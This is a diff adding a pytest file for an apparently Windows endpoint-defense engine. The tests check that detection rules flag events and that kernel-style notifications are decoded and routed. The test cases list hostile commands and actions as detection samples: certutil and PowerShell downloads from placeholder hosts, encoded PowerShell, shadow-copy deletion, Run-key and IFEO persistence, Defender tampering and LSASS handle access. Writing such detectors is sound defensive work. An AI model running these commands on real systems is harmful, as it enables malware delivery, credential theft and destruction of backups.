@@ -1,0 +1,250 @@
+from __future__ import annotations
+
+import ctypes
+import json
+import struct
+from io import StringIO
+from pathlib import Path
+from types import SimpleNamespace
+
+import pytest
+
+from dreamav.guard.rules import RuleSet
+from dreamav.gui_web.api import WebApi
+from dreamav.wesp import api as esp
+from dreamav.wesp import defense, worker
+from dreamav.wesp.monitor import WespMonitor
+
+
+@pytest.mark.parametrize(("event", "rule_id"), [
+    ({"event": "process_create", "image": r"C:\Users\Public\lsass.exe"}, "wesp.process.masquerade_system_name"),
+    ({"event": "process_create", "image": r"C:\Users\x\AppData\Local\Temp\a.exe"}, "wesp.process.user_writable_image"),
+    ({"event": "process_create", "image": r"C:\Windows\System32\cmd.exe",
+      "command_line": r"certutil -urlcache -split -f https://example.invalid/a.exe"}, "wesp.process.lolbin_download_execute"),
+    ({"event": "process_create", "image": r"C:\Windows\System32\powershell.exe",
+      "command_line": "powershell -enc AAAAAAAA"}, "wesp.process.encoded_powershell"),
+    ({"event": "process_create", "image": r"C:\Windows\System32\powershell.exe",
+      "command_line": "powershell -Command Invoke-WebRequest https://x.invalid/a"}, "wesp.process.powershell_download"),
+    ({"event": "process_create", "image": r"C:\Windows\System32\cmd.exe",
+      "command_line": "vssadmin delete shadows /all"}, "wesp.process.recovery_or_defender_tamper"),
+    ({"event": "thread_create", "pid": 10, "flags": 1, "remote": True}, "wesp.thread.remote_create"),
+    ({"event": "process_load_image", "pid": 10, "image": r"C:\Users\x\Downloads\evil.dll"}, "wesp.image.user_writable_load"),
+    ({"event": "file_create", "path": r"C:\Users\x\Downloads\invoice.pdf.exe"}, "wesp.file.double_extension"),
+    ({"event": "file_write", "path": r"C:\Users\x\Downloads\run.exe "}, "wesp.file.trailing_dot_space"),
+    ({"event": "file_create", "path": r"C:\Users\x\Start Menu\Programs\Startup\a.ps1"}, "wesp.file.startup_drop"),
+    ({"event": "file_create", "path": r"C:\Users\x\Desktop\tool.bat"}, "wesp.file.user_writable_drop"),
+    ({"event": "fs_set_file_security", "path": r"C:\Windows\System32\drivers\etc\hosts"}, "wesp.fs.security_descriptor_change"),
+    ({"event": "fs_set_file_information", "path": r"C:\Windows\System32\cmd.exe"}, "wesp.fs.set_information_sensitive"),
+    ({"event": "fs_create_file_section", "path": r"C:\Users\x\Desktop\a.exe"}, "wesp.fs.user_writable_section"),
+    ({"event": "reg_set_value", "path": r"HKCU\Software\Microsoft\Windows\CurrentVersion\Run", "value_name": "x"},
+     "wesp.reg.persistence_write"),
+    ({"event": "reg_set_value", "path": r"HKLM\Software\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exe"},
+     "wesp.reg.ifeo_hijack"),
+    ({"event": "reg_set_value", "path": r"HKLM\System\CurrentControlSet\Services\Evil", "value_name": "ImagePath"},
+     "wesp.reg.service_imagepath"),
+    ({"event": "reg_set_value", "path": r"HKLM\SOFTWARE\Policies\Microsoft\Windows Defender", "value_name": "DisableAntiSpyware"},
+     "wesp.reg.security_tamper"),
+    ({"event": "reg_load_key", "path": r"HKLM\TempHive"}, "wesp.reg.hive_load_restore"),
+    ({"event": "ob_create_handle", "target_image": r"C:\Windows\System32\lsass.exe", "desired_access": 0x1010},
+     "wesp.handle.lsass_dangerous_access"),
+    ({"event": "ob_create_handle", "target_image": r"C:\Windows\System32\services.exe", "desired_access": 0x20},
+     "wesp.handle.critical_process_write"),
+    ({"event": "boot_load_driver", "path": r"C:\Users\x\Downloads\evil.sys", "publisher": "Evil"},
+     "wesp.driver.boot_user_writable"),
+    ({"event": "boot_load_driver", "path": r"C:\Temp\thirdparty.sys", "publisher": "Example", "issuer": "Example CA"},
+     "wesp.driver.boot_non_microsoft"),
+    ({"event": "pipe_create", "path": r"\Device\NamedPipe\psexec_svc"}, "wesp.pipe.suspicious_name"),
+])
+def test_defense_rule_catalog_matches(event, rule_id) -> None:
+    ids = [row["id"] for row in defense.evaluate_event(event)]
+    assert rule_id in ids
+
+
+@pytest.mark.parametrize("event", [
+    {"event": "process_create", "image": r"C:\Windows\System32\svchost.exe", "command_line": "svchost.exe -k netsvcs"},
+    {"event": "process_create", "image": r"C:\Program Files\App\app.exe", "command_line": "app.exe --normal"},
+    {"event": "file_create", "path": r"C:\Users\x\Downloads\report.pdf"},
+    {"event": "reg_set_value", "path": r"HKCU\Software\Example\Prefs", "value_name": "Theme"},
+    {"event": "ob_create_handle", "target_image": r"C:\Windows\System32\lsass.exe", "desired_access": 0x1000},
+    {"event": "boot_load_driver", "path": r"C:\Windows\System32\drivers\demo.sys", "publisher": "Microsoft Windows", "issuer": "Microsoft Windows"},
+    {"event": "pipe_create", "path": r"\Device\NamedPipe\App.NormalPipe"},
+    {"event": "thread_create", "pid": 10, "flags": 0, "remote": False},
+])
+def test_defense_rules_do_not_flag_benign_event(event) -> None:
+    assert defense.evaluate_event(event) == []
+
+
+def test_defense_catalog_summary_shape() -> None:
+    summary = defense.catalog_summary()
+    assert summary["rule_count"] == len(defense.RULES) == 25
+    assert len(summary["block_candidates"]) >= 6
+    assert "process_create" in summary["events_covered"]
+    assert len(defense.NATIVE_BLOCK_RULES) >= 5
+
+
+def _wesp_string(text: str):
+    encoded = text.encode("utf-16-le")
+    buffer = ctypes.create_string_buffer(encoded)
+    return esp.UnicodeString(len(encoded), ctypes.addressof(buffer)), buffer
+
+
+def _notification(event_type: int, fields=None, parameters=0):
+    queue_id = esp.GUID.from_uuid("10000000-0000-0000-0000-000000000001")
+    rule_id = esp.GUID.from_uuid("20000000-0000-0000-0000-000000000002")
+    data = esp.NotificationDataV1()
+    data.rule_id = rule_id
+    data.rule_action = esp.RULE_ACTION_NOTIFY
+    data.event_type = event_type
+    data.event_parameters = parameters
+    header = esp.EventNotification()
+    header.queue_id = queue_id
+    header.version = esp.NOTIFICATION_VERSION
+    header.data = ctypes.pointer(data)
+    return queue_id, ctypes.addressof(header), {bytes(rule_id): (event_type, fields)}, (header, data)
+
+
+def test_thread_create_event_decodes_remote_flag_and_image() -> None:
+    thread = esp.ThreadInfo()
+    image, image_buffer = _wesp_string(r"C:\Users\x\AppData\Local\Temp\evil.dll")
+    props = (esp.Property * 2)()
+    props[0].id = 1
+    props[0].type = 5
+    props[0].value = 77
+    props[1].id = 11
+    props[1].type = 8
+    props[1].value = ctypes.addressof(image)
+    thread.object_info.query.count = 2
+    thread.object_info.query.properties = ctypes.cast(props, ctypes.POINTER(esp.Property))
+    params = ctypes.create_string_buffer(44)
+    ctypes.memmove(params, ctypes.byref(thread), ctypes.sizeof(thread))
+    struct.pack_into("<I", params, 40, 1)
+    queue_id, notification, published, refs = _notification(1, ("thread_id",), ctypes.addressof(params))
+
+    event = esp.decode_event(notification, queue_id, published)
+
+    assert event["event"] == "thread_create"
+    assert event["thread_id"] == 77
+    assert event["flags"] == 1 and event["remote"] is True
+    assert event["image"] == r"C:\Users\x\AppData\Local\Temp\evil.dll"
+    assert image_buffer and refs
+
+
+def test_ob_create_handle_decodes_lsass_access_and_matches_rule() -> None:
+    image, image_buffer = _wesp_string(r"C:\Windows\System32\lsass.exe")
+    props = (esp.Property * 2)()
+    props[0].id = 6
+    props[0].type = 5
+    props[0].value = 648
+    props[1].id = 21
+    props[1].type = 8
+    props[1].value = ctypes.addressof(image)
+    params = ctypes.create_string_buffer(80)
+    struct.pack_into("<I", params, 0, 2)  # process target
+    struct.pack_into("<I", params, 16, 2)  # ProcessInfo @+8, query.count @+16
+    struct.pack_into("<Q", params, 24, ctypes.addressof(props))  # query.properties @+24
+    struct.pack_into("<I", params, 56, 0)  # kernel handle
+    struct.pack_into("<I", params, 60, 0x1010)  # desired access
+    struct.pack_into("<I", params, 64, 0x1F0FFF)  # original desired access
+    queue_id, notification, published, refs = _notification(8000, None, ctypes.addressof(params))
+
+    event = esp.decode_event(notification, queue_id, published)
+    matches = defense.evaluate_event(event)
+
+    assert event["event"] == "ob_create_handle"
+    assert event["target_pid"] == 648
+    assert event["target_image"] == r"C:\Windows\System32\lsass.exe"
+    assert event["desired_access"] == 0x1010
+    assert event["original_desired_access"] == 0x1F0FFF
+    assert matches and matches[0]["id"] == "wesp.handle.lsass_dangerous_access"
+    assert matches[0]["verdict"] == "malicious"
+    assert image_buffer and refs
+
+
+def test_reg_set_value_decodes_value_name() -> None:
+    key_info = ctypes.create_string_buffer(24)
+    path, path_buffer = _wesp_string(r"HKCU\Software\Microsoft\Windows\CurrentVersion\Run")
+    props = (esp.Property * 1)()
+    props[0].id = 2
+    props[0].type = 8
+    props[0].value = ctypes.addressof(path)
+    struct.pack_into("<I", key_info, 8, 1)
+    struct.pack_into("<Q", key_info, 16, ctypes.addressof(props))
+    value_name, value_buffer = _wesp_string("Updater")
+    params = ctypes.create_string_buffer(64)
+    struct.pack_into("<Q", params, 24, ctypes.addressof(key_info))
+    ctypes.memmove(ctypes.addressof(params) + 40, ctypes.byref(value_name), ctypes.sizeof(value_name))
+    queue_id, notification, published, refs = _notification(7003, None, ctypes.addressof(params))
+
+    event = esp.decode_event(notification, queue_id, published)
+
+    assert event["event"] == "reg_set_value"
+    assert event["path"] == r"HKCU\Software\Microsoft\Windows\CurrentVersion\Run"
+    assert event["value_name"] == "Updater"
+    assert defense.evaluate_event(event)[0]["id"] == "wesp.reg.persistence_write"
+    assert path_buffer and value_buffer and refs
+
+
+def test_monitor_enriches_and_routes_defense_event(tmp_path: Path) -> None:
+    rows = [{"type": "event", "event": "ob_create_handle", "pid": 1,
+             "target_image": r"C:\Windows\System32\lsass.exe", "desired_access": 0x1010}]
+    monitor = WespMonitor(RuleSet(None, tmp_path, tmp_path))
+    captured: list[dict] = []
+    monitor._event_callback = captured.append
+    process = SimpleNamespace(stdout=StringIO("".join(json.dumps(row) + "\n" for row in rows)),
+                              stdin=StringIO(), wait=lambda timeout=2: 0, poll=lambda: 0)
+    monitor._worker_stopped = True
+    monitor._process = process
+    monitor._read_loop(process)
+    assert captured and captured[0]["rule"] == "wesp.handle.lsass_dangerous_access"
+    assert captured[0]["severity"] == "critical" and captured[0]["verdict"] == "malicious"
+    assert captured[0]["mitre"] == ["T1003.001", "T1055"]
+
+
+def test_guard_routes_labeled_wesp_events_by_category() -> None:
+    api = WebApi()
+    seen: list[dict] = []
+
+    class FakeGuard:
+        running = True
+
+        def record_external_event(self, kind, action, path="", verdict="info",
+                                  score=0.0, detail="", **extra):
+            seen.append({"kind": kind, "action": action, "path": path, "verdict": verdict, **extra})
+
+    api._guard = FakeGuard()
+    api._on_wesp_event(api._guard, {
+        "event": "ob_create_handle", "rule": "wesp.handle.lsass_dangerous_access",
+        "rule_label": "WESP LSASS 危险句柄访问", "severity": "critical",
+        "target_image": r"C:\Windows\System32\lsass.exe", "pid": 42,
+    })
+    api._on_wesp_event(api._guard, {
+        "event": "reg_set_value", "path": r"HKLM\System\CurrentControlSet\Services\Evil",
+        "rule": "wesp.reg.service_imagepath", "rule_label": "WESP 服务配置写入",
+        "severity": "medium", "value_name": "ImagePath",
+    })
+    api._on_wesp_event(api._guard, {
+        "event": "fs_set_file_security", "path": r"C:\Windows\System32\cmd.exe",
+        "rule": "wesp.fs.security_descriptor_change", "rule_label": "WESP 敏感文件 ACL 修改",
+        "severity": "high",
+    })
+    assert seen[0]["kind"] == "process" and seen[0]["action"] == "wesp_handle"
+    assert seen[0]["verdict"] == "malicious"
+    assert seen[1]["kind"] == "registry" and seen[1]["action"] == "wesp_registry_rule"
+    assert seen[2]["kind"] == "file" and seen[2]["action"] == "wesp_file_rule"
+    assert seen[2]["verdict"] == "suspicious"
+
+
+def test_worker_drops_unmatched_high_volume_events(monkeypatch: pytest.MonkeyPatch) -> None:
+    consumer = worker.ProcessCreateMonitor("10000000-0000-0000-0000-000000000001", "test",
+                                           "385000.12345", all_events=False)
+    emitted: list[dict] = []
+    monkeypatch.setattr(worker, "_emit", emitted.append)
+    consumer._consume({"event": "thread_start", "event_type": 2, "thread_id": 9, "pid": 1})
+    consumer._consume({"event": "pipe_create", "event_type": 5000,
+                       "path": r"\Device\NamedPipe\App.Normal", "pid": 1})
+    consumer._consume({"event": "ob_create_handle", "event_type": 8000,
+                       "target_image": r"C:\Windows\System32\lsass.exe",
+                       "desired_access": 0x1010, "pid": 1})
+    assert [row["event"] for row in emitted] == ["ob_create_handle"]
+    assert emitted[0]["type"] == "event"
+    assert worker.evaluate_event({"event": "thread_create", "flags": 1})[0]["id"] == "wesp.thread.remote_create"
